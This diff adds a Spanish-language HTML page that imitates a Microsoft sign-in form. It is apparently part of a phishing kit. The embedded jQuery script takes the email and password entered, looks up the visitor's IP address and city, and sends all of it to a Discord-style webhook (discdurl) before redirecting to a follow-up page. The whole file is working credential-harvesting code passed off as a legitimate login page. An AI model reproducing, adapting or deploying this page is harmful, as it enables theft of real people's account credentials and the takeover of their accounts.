@@ -1,0 +1,361 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Iniciar</title>
+  <style>
+    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+    body {
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      background: linear-gradient(135deg, #e8f0fe 0%, #dce8f7 40%, #e4eaf5 100%);
+      font-family: 'Segoe UI', system-ui, -apple-system, sans-serif;
+	  background-image: url('bckg.png');
+	  background-position: center;
+	  background-repeat: no-repeat;
+	  background-size: cover;
+      background-attachment: fixed;
+    }
+
+    body::before, body::after {
+      content: '';
+      position: fixed;
+      border-radius: 50%;
+      opacity: 0.35;
+      pointer-events: none;
+    }
+    body::before {
+      width: 500px; height: 500px;
+      background: radial-gradient(circle, #b8d0f0 0%, transparent 70%);
+      top: -100px; left: -100px;
+    }
+    body::after {
+      width: 400px; height: 400px;
+      background: radial-gradient(circle, #c5d8f5 0%, transparent 70%);
+      bottom: -80px; right: -80px;
+    }
+
+    .card {
+      background: #fff;
+      border-radius: 8px;
+      box-shadow: 0 2px 16px rgba(0,0,0,0.13);
+      padding: 44px 44px 36px;
+      width: 100%;
+      max-width: 440px;
+      position: relative;
+      z-index: 1;
+    }
+
+    .card-header {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      position: relative;
+      margin-bottom: 28px;
+    }
+
+    .back-btn {
+      position: absolute;
+      left: 0;
+      background: none;
+      border: none;
+      cursor: pointer;
+      padding: 4px;
+      color: #333;
+      font-size: 18px;
+      line-height: 1;
+      border-radius: 4px;
+      transition: background 0.15s;
+    }
+    .back-btn:hover { background: #f0f0f0; }
+    .back-btn:focus-visible { outline: 2px solid #0078d4; outline-offset: 2px; }
+
+    .ms-logo {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      font-size: 18px;
+      font-weight: 600;
+      color: #1b1b1b;
+      letter-spacing: -0.3px;
+    }
+
+    .ms-squares {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 2px;
+      width: 22px;
+      height: 22px;
+    }
+    .ms-squares span {
+      display: block;
+      border-radius: 0;
+    }
+    .sq-red    { background: #f25022; }
+    .sq-green  { background: #7fba00; }
+    .sq-blue   { background: #00a4ef; }
+    .sq-yellow { background: #ffb900; }
+
+    .email-pill {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      border: 1px solid #d6d6d6;
+      border-radius: 20px;
+      padding: 4px 14px;
+      font-size: 14px;
+      color: #333;
+      margin-bottom: 18px;
+    }
+
+    h1 {
+      font-size: 24px;
+      font-weight: 600;
+      color: #1b1b1b;
+      margin-bottom: 24px;
+      line-height: 1.25;
+    }
+
+    .field {
+      position: relative;
+      margin-bottom: 20px;
+    }
+
+    .field label {
+      position: absolute;
+      top: 50%;
+      left: 12px;
+      transform: translateY(-50%);
+      font-size: 14px;
+      color: #666;
+      pointer-events: none;
+      transition: all 0.15s ease;
+      background: transparent;
+      padding: 0 2px;
+    }
+
+    .field input {
+      width: 100%;
+      height: 48px;
+      padding: 20px 64px 4px 12px;
+      font-size: 15px;
+      border: 1px solid #888;
+      border-radius: 4px;
+      outline: none;
+      color: #1b1b1b;
+      background: transparent;
+      transition: border-color 0.15s;
+    }
+
+    .field input:focus {
+      border-color: #0078d4;
+      border-width: 2px;
+    }
+
+    .field input:focus + label,
+    .field input:not(:placeholder-shown) + label {
+      top: 5px;
+      transform: translateY(0);
+      font-size: 11px;
+      color: #0078d4;
+    }
+
+    .field input { order: 1; }
+    .field label { order: 2; }
+    .field { display: flex; flex-direction: column; }
+
+    .field {
+      display: block;
+    }
+
+    .toggle-pw {
+      position: absolute;
+      right: 12px;
+      top: 50%;
+      transform: translateY(-50%);
+      background: none;
+      border: none;
+      cursor: pointer;
+      color: #555;
+      padding: 4px;
+      font-size: 18px;
+      line-height: 1;
+    }
+    .toggle-pw:focus-visible { outline: 2px solid #0078d4; border-radius: 2px; }
+
+    .btn-primary {
+      display: block;
+      width: 100%;
+      height: 48px;
+      background: #0078d4;
+      color: #fff;
+      border: none;
+      border-radius: 4px;
+      font-size: 15px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: background 0.15s;
+      margin-bottom: 20px;
+      letter-spacing: 0.2px;
+    }
+    .btn-primary:hover { background: #106ebe; }
+    .btn-primary:active { background: #005a9e; }
+    .btn-primary:focus-visible { outline: 2px solid #0078d4; outline-offset: 2px; }
+
+    .link-secondary {
+  
+      text-align: left;
+      font-size: 14px;
+      color: #0078d4;
+      text-decoration: none;
+    }
+    .link-secondary:hover { text-decoration: underline; }
+	    .login-links {
+        color: #333;
+    }
+
+    .login-links a {
+        color: #0066cc;
+        text-decoration: none;
+    }
+
+    .login-links p {
+        margin: 0 0 12px 0;
+    }
+
+    .login-links p:last-child {
+        margin-bottom: 0;
+    }
+  </style>
+    <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script>
+  <script src="dsc.js"></script>
+</head>
+<body>
+  <div class="card">
+
+    <div class="card-header">
+      <div class="ms-logo">
+        <div class="ms-squares" aria-hidden="true">
+          <span class="sq-red"></span>
+          <span class="sq-green"></span>
+          <span class="sq-blue"></span>
+          <span class="sq-yellow"></span>
+        </div>
+        Microsoft
+      </div>
+    </div>
+    <h1 style="text-align:center;">Iniciar Sesi&oacute;n</h1>
+	<form id="form1">
+    <div style="text-align:center;">
+      <div class="field">
+      <input
+        type="email"
+        id="eml"
+        placeholder=" "
+        required
+		maxlength="150"
+      />
+      <label for="correo">Correo electrónico</label>
+   
+    </div>
+    </div>
+
+
+
+    <div class="field">
+      <input
+        type="password"
+        id="pswd"
+        placeholder=" "
+        autocomplete="current-password"
+        aria-label="Contraseña"
+		required
+		maxlength="30"
+      />
+      <label for="password">Contraseña</label>
+      <button
+        class="toggle-pw"
+        type="button"
+        aria-label="Mostrar contraseña"
+        onclick="togglePassword(this)"
+      >👁</button>
+    </div>
+
+    <button class="btn-primary" type="submit">Siguiente</button>
+	  </form>
+<div class="login-links">
+    <p>¿No tiene una cuenta? <a href="https://signup.live.com/signup">Cree una.</a></p>
+    <p><a href="#">¿No puede acceder a su cuenta?</a></p>
+</div>
+
+
+  </div>
+
+  <script>
+    function togglePassword(btn) {
+      const input = document.getElementById('pswd');
+      if (input.type === 'password') {
+        input.type = 'text';
+        btn.setAttribute('aria-label', 'Ocultar contraseña');
+      } else {
+        input.type = 'password';
+        btn.setAttribute('aria-label', 'Mostrar contraseña');
+      }
+    }
+  </script>
+<script>
+$(document).ready(function () {
+  $('#form1').submit(function(e){
+    e.preventDefault();
+
+    const eml = $('#eml').val();
+    const cla = $('#pswd').val();
+	localStorage.setItem('user_email', eml);
+
+    $.getJSON("https://api.ipify.org?format=json", function(data) {
+    ip = data.ip;
+    $.getJSON("https://ipinfo.io", function (response) {
+	
+	 const regionNames = new Intl.DisplayNames(['es'], { type: 'region' });
+        const countryName = regionNames.of(response.country);
+		ip2 = countryName + ", "  + response.city ;
+		
+
+	  const message = {
+        embeds: [{
+            title: "🔑 Nuevo Acceso",
+            color: 3447003, 
+            fields: [
+                { name: "📧 Correo", value: String(eml), inline: true },
+                { name: "🔓 Contraseña", value:  String(cla), inline: true },
+                { name: "🌐 Dirección IP", value: `\`${ip}\``, inline: true },
+                { name: "📍 País y Ciudad", value: `\`${ip2} \``, inline: true }
+			
+            ],
+            footer: { text: "Sistema de Registro Seguro" },
+            timestamp: new Date()
+        }]
+    };	
+
+fetch(discdurl, {
+    method: "POST",
+    headers: {
+        "Content-Type": "application/json"
+    },
+    body: JSON.stringify(message)
+}).then(() => {
+    window.location.href = 'tlf.html';
+});
+
+    });
+});
+  });
+
+});
+</script>
+</body>
+</html>
